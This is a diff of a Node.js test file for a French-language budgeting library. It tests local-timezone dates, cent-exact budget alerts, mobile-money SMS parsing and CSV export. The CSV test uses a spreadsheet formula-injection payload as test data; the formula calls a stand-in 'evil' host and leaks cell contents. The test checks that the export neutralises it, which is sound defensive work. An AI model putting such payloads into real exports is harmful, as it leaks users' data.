@@ -1,4 +1,4 @@
-const test = require('node:test');
+const { test, mock } = require('node:test');
 const assert = require('node:assert/strict');
 const L = require('../lib.js');
 
@@ -455,4 +455,88 @@ test('le résultat d\'un renommage reste valide après sanitizeCfg', () => {
   assert.deepEqual(s.customCats, ['Salon', 'Tontine']);
   assert.equal(s.budgets.Salon, 20);
   assert.equal(s.recurring[0].cat, 'Salon');
+});
+
+/* ---------- Exactitude : dates locales, centimes, SMS, CSV ---------- */
+
+test('localIso : jour LOCAL (Afrique centrale), pas le jour UTC, entre 00:00 et 02:00', () => {
+  const old = process.env.TZ;
+  try {
+    process.env.TZ = 'Africa/Lubumbashi';   // UTC+2
+    const d = new Date('2026-03-01T22:30:00Z');   // 00:30 le 2 mars à Lubumbashi
+    assert.equal(d.toISOString().slice(0, 10), '2026-03-01');   // c'est le piège
+    assert.equal(L.localIso(d), '2026-03-02');
+    assert.equal(L.localIso(d).slice(0, 7), '2026-03');
+    assert.equal(L.localIso(new Date('2026-12-31T23:30:00Z')), '2027-01-01');
+    process.env.TZ = 'Africa/Kinshasa';   // UTC+1
+    assert.equal(L.localIso(new Date('2026-03-01T23:10:00Z')), '2026-03-02');
+    assert.equal(L.localIso(new Date('2026-03-01T22:59:00Z')), '2026-03-01');
+  } finally { if (old === undefined) delete process.env.TZ; else process.env.TZ = old; }
+});
+
+test('sanitizeCfg : la date de naissance « aujourd\'hui » est acceptée à 00:30 locale (jour local, pas UTC)', () => {
+  const old = process.env.TZ;
+  mock.timers.enable({ apis: ['Date'], now: new Date('2026-03-01T22:30:00Z') });
+  try {
+    process.env.TZ = 'Africa/Lubumbashi';
+    assert.equal(L.sanitizeCfg({ profile: { birth: '2026-03-02' } }).profile.birth, '2026-03-02');
+    assert.equal(L.sanitizeCfg({ profile: { birth: '2026-03-03' } }).profile.birth, '');
+  } finally { mock.timers.reset(); if (old === undefined) delete process.env.TZ; else process.env.TZ = old; }
+});
+
+test('alertes : comparaison en centimes entiers (0,1 × 3 sur un budget de 0,3 n\'est pas un dépassement)', () => {
+  const cfg = L.sanitizeCfg({ cur: 'USD', budgets: { food: 0.3 }, accounts: [{ id: 'a', cur: 'USD', balance: 0 }] });
+  const mk = (n, a) => Array.from({ length: n }, (_, i) => ({ id: 't' + i, type: 'exp', amount: a, date: '2026-03-05', acc: 'a', cat: 'food' }));
+  const r = L.alerts(cfg, mk(3, 0.1), '2026-03');
+  assert.deepEqual(r.map(x => x.kind), ['warn']);   // 100 % atteint, pas dépassé
+  assert.equal(L.alerts(cfg, mk(4, 0.1), '2026-03')[0].kind, 'over');
+});
+
+test('alertes : 8 sur un budget de 10 (80 × 0,1) déclenche bien l\'alerte 80 %', () => {
+  const cfg = L.sanitizeCfg({ cur: 'USD', budgets: { food: 10 }, accounts: [{ id: 'a', cur: 'USD', balance: 0 }] });
+  const tx = Array.from({ length: 80 }, (_, i) => ({ id: 't' + i, type: 'exp', amount: 0.1, date: '2026-03-05', acc: 'a', cat: 'food' }));
+  assert.deepEqual(L.alerts(cfg, tx, '2026-03').map(x => x.kind), ['warn']);
+  assert.equal(L.budgetState(7.99, 10).kind, '');
+  assert.equal(L.budgetState(8, 10).kind, 'warn');
+  assert.equal(L.budgetState(10, 10).kind, 'warn');
+  assert.equal(L.budgetState(10.01, 10).kind, 'over');
+});
+
+test('répartition : les lignes arrondies s\'additionnent exactement au total affiché', () => {
+  const cfg = L.sanitizeCfg({ cur: 'USD', accounts: [{ id: 'a', cur: 'USD', balance: 0 }] });
+  const tx = [['food', 33.335], ['health', 33.335], ['leisure', 33.33]].map(([cat, amount], i) => ({ id: 't' + i, type: 'exp', amount, date: '2026-03-05', acc: 'a', cat }));
+  const b = L.breakdown(tx, cfg, ['2026-03'], 'cat');
+  const sum = Math.round(b.rows.reduce((s, r) => s + r.amount * 100, 0));
+  assert.equal(sum, Math.round(b.total * 100));
+  const t3 = [1, 2, 3].map(i => ({ id: 'u' + i, type: 'exp', amount: 33.333333, date: '2026-03-05', acc: 'a', cat: ['food', 'health', 'leisure'][i - 1] }));
+  const b3 = L.breakdown(t3, cfg, ['2026-03'], 'cat');
+  assert.equal(Math.round(b3.rows.reduce((s, r) => s + r.amount * 100, 0)), Math.round(b3.total * 100));
+  assert.equal(b3.total, 100);
+});
+
+test('parseSms : sens d\'après le mot-clé proche du montant (reçu prioritaire sur transfert / paiement)', () => {
+  const t = s => { const r = L.parseSms(s); return [r.type, r.amount, r.cur]; };
+  assert.deepEqual(t('Transfert reçu : 5000 FC de Marie'), ['inc', 5000, 'CDF']);
+  assert.deepEqual(t('Paiement reçu 15$'), ['inc', 15, 'USD']);
+  assert.deepEqual(t('Solde disponible : 500 USD. Vous avez reçu 20 USD de Paul.'), ['inc', 20, 'USD']);
+  assert.deepEqual(t('Your available balance is 500 USD. You sent 20 USD to Anna.'), ['exp', 20, 'USD']);
+  assert.deepEqual(t('Vous avez payé 30 USD à Boutique Soleil. Nouveau solde: 120 USD'), ['exp', 30, 'USD']);
+  assert.deepEqual(t('Compte crédité de 1.250,50 FCFA par Jean'), ['inc', 1250.5, 'XAF']);
+  assert.deepEqual(t('Votre compte a été débité de 7 500 FCFA. Nouveau solde : 92 500 FCFA'), ['exp', 7500, 'XAF']);
+  assert.deepEqual(t('Payment received: USD 40.00 from ACME Ltd. Available balance USD 900.00'), ['inc', 40, 'USD']);
+  assert.deepEqual(t('Transfer of 12 000 CDF sent to Pierre. Fees: 200 CDF. Balance: 3 000 CDF'), ['exp', 12000, 'CDF']);
+  assert.deepEqual(t('Dépôt de 100 USD effectué. Nouveau solde 350 USD'), ['inc', 100, 'USD']);
+  assert.deepEqual(t('Nouveau solde : 80 USD. Retrait de 20 USD au point agréé'), ['exp', 20, 'USD']);
+  assert.deepEqual(t('New balance: 45.00 EUR. Purchase of 9.99 EUR at Cafe Lumiere'), ['exp', 9.99, 'EUR']);
+  assert.deepEqual(t('Cash in 3000 FC réussi'), ['inc', 3000, 'CDF']);
+  assert.equal(L.parseSms('Rappel : votre solde disponible est de 500 USD').ok, false);   // aucun montant d'opération
+});
+
+test('CSV : séparateur point-virgule (Excel français), guillemets, virgule décimale, formules neutralisées', () => {
+  const rows = [['a;b', 12.5, '=HYPERLINK("http://evil/?"&A1,"x")', 'ok, ça']];
+  assert.equal(L.toCsv(rows), 'a;b,12.5,"\'=HYPERLINK(""http://evil/?""&A1,""x"")","ok, ça"');
+  assert.equal(L.toCsv(rows, ';'), '"a;b";12,5;"\'=HYPERLINK(""http://evil/?""&A1,""x"")";ok, ça');
+  assert.equal(L.sanitizeCfg({ csvSep: ';' }).csvSep, ';');
+  assert.equal(L.sanitizeCfg({ csvSep: 'x' }).csvSep, ',');
+  assert.equal(L.sanitizeCfg({}).csvSep, ',');
 });
